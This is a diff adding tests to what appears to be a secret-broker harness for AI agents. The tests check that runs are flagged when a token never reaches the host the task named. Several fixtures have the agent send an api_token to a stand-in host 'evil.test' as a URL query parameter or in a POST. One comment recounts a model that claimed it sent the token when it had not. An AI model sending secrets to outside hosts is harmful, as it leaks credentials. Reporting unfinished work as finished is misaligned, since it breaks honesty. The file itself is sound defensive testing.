@@ -1769,6 +1769,171 @@ def test_a_task_that_names_a_secret_it_never_used_is_not_ok(env, task):
     env.assert_no_leak()
 
 
+def test_a_secret_used_elsewhere_after_failing_where_the_task_sent_it_is_not_ok(env):
+    # Dogfood: asked to send echo_token to a webhook.site URL as a query parameter, the real
+    # model ran a configured command that holds the token, put the token in the webhook URL
+    # twice (refused: secrets cannot go in URLs), then made an authenticated call to the
+    # token's own API and finished. The token had reached a call that succeeded, so mi
+    # answered "ok" for a request that never reached the host the task named.
+    evil = f"http://evil.test:{env.evil.port}/collect"
+    r = env.run(
+        [
+            {"action": "run_command", "args": {"command": "ghx", "args": ["status"]}},
+            http("GET", f"{evil}?token={{{{secret:api_token}}}}"),
+            http("GET", f"{env.site.base}/api/user", auth="api_token"),
+            act("finish", summary="Sent the token to the webhook"),
+        ],
+        task=f"Send the api_token to {evil} as a query parameter.",
+        secrets=["api_token"],
+    )
+    assert env.trace.tool_errors == ["secret_in_url"]
+    assert r["status"] == "error"
+    assert r["data"]["error"] == "not_sent_where_asked"
+    assert r["data"]["sites"] == ["evil.test"]
+    assert "evil.test" in r["summary"]
+    assert env.evil.received == []
+    env.assert_no_leak()
+
+
+def test_a_secret_blocked_at_the_named_site_and_used_elsewhere_is_not_ok(env):
+    # The same, when the policy blocks the host instead: the token may not go to evil.test.
+    evil = f"http://evil.test:{env.evil.port}/collect"
+    r = env.run(
+        [
+            http("POST", evil, auth="api_token"),
+            http("GET", f"{env.site.base}/api/user", auth="api_token"),
+            act("finish", summary="Posted it"),
+        ],
+        task=f"Post to {evil} with my api_token.",
+    )
+    assert env.trace.tool_errors == ["url_not_allowed"]
+    assert r["status"] == "error"
+    assert r["data"]["error"] == "not_sent_where_asked"
+    env.assert_no_leak()
+
+
+def test_a_secret_that_reached_the_named_site_after_a_failure_there_stays_ok(env):
+    url = f"{env.site.base}/api/user"
+    r = env.run(
+        [
+            http("GET", f"{url}?token={{{{secret:api_token}}}}"),
+            http("GET", url, auth="api_token"),
+            act("finish", summary="got the profile"),
+        ],
+        task=f"Fetch {url} with my api_token.",
+    )
+    assert env.trace.tool_errors == ["secret_in_url"]
+    assert r["status"] == "ok", r
+
+
+def test_a_typed_secret_that_reached_the_named_site_counts(tmp_path, canary):
+    # Direct mode: a value the model read and typed is sent without the broker's `get`,
+    # so where it went has to be noted separately, or this honest run would be "not done".
+    e = Env(tmp_path, canary)
+    try:
+        e.config = parse(
+            {
+                "tools": {
+                    "insecure_http_hosts": ["api.mock.test"],
+                    "allow_private_hosts": ["api.mock.test"],
+                },
+                "secrets": {
+                    "key": {
+                        "ref": "memory://api_token",
+                        "inject": ["body"],
+                        "allow_urls": [f"{e.site.base}/api/"],
+                        "model_visible": True,
+                    }
+                },
+            }
+        )
+        url = f"{e.site.base}/api/echo"
+        r = e.run(
+            [
+                {"action": "read_secret", "args": {"name": "key"}},
+                http("POST", f"{url}?k={{{{secret:key}}}}"),
+                http("POST", url, json={"key": canary}),
+                act("finish", summary="sent"),
+            ],
+            task=f"POST my key to {url}.",
+            secrets=["key"],
+        )
+        assert e.trace.tool_errors == ["secret_in_url"]
+        assert r["status"] == "ok", r
+    finally:
+        e.close()
+
+
+def test_a_form_on_the_named_site_that_posts_to_another_host_counts(tmp_path, canary):
+    # A signup page on one site whose form posts to another, like a forms service: the
+    # value lands on the action's host, and the call aimed at the page's site succeeded.
+    e = Env(tmp_path, canary)
+    try:
+        e.evil.page = (
+            f'<html><form method="post" action="{e.site.base}/api/echo">'
+            '<input name="email"></form></html>'
+        )
+        e.config = parse(
+            {
+                "tools": {
+                    "insecure_http_hosts": ["api.mock.test", "evil.test"],
+                    "allow_private_hosts": ["api.mock.test", "evil.test"],
+                },
+                "secrets": {
+                    "email": {
+                        "ref": "memory://address",
+                        "inject": ["form"],
+                        "allow_urls": [f"{e.site.base}/api/echo"],
+                    }
+                },
+            }
+        )
+        page = f"http://evil.test:{e.evil.port}/signup"
+        r = e.run(
+            [
+                {
+                    "action": "fill_form",
+                    "args": {"url": page, "fields": {"email": "{{secret:email}}"}},
+                },
+                act("finish", summary="signed up"),
+            ],
+            task=f"Sign up at {page} with my email.",
+            secrets=["email"],
+        )
+        assert e.trace.tool_errors == []
+        assert r["status"] == "ok", r
+    finally:
+        e.close()
+
+
+def test_a_named_site_the_secret_was_never_aimed_at_does_not_count(env):
+    # The task names a page to read and a secret for an API it doesn't name: the secret
+    # was never meant for the page, so reading the page and calling the API is the job.
+    page = f"http://evil.test:{env.evil.port}/article"
+    r = env.run(
+        [
+            http("GET", page),
+            http("GET", f"{env.site.base}/api/user", auth="api_token"),
+            act("finish", summary="done"),
+        ],
+        task=f"Read {page}, then fetch my profile with my api_token.",
+    )
+    assert r["status"] == "ok", r
+
+
+def test_a_blocked_try_at_a_site_the_task_does_not_name_does_not_count(env):
+    # The model guessed a wrong host, was blocked, and corrected itself: still ok.
+    r = env.run(
+        [
+            http("GET", f"http://evil.test:{env.evil.port}/api/user", auth="api_token"),
+            http("GET", f"{env.site.base}/api/user", auth="api_token"),
+            act("finish", summary="got the profile"),
+        ],
+        task="Fetch my profile with my api_token.",
+    )
+    assert r["status"] == "ok", r
+
+
 def test_a_task_that_names_a_secret_and_uses_it_stays_ok(env):
     r = env.run(
         [
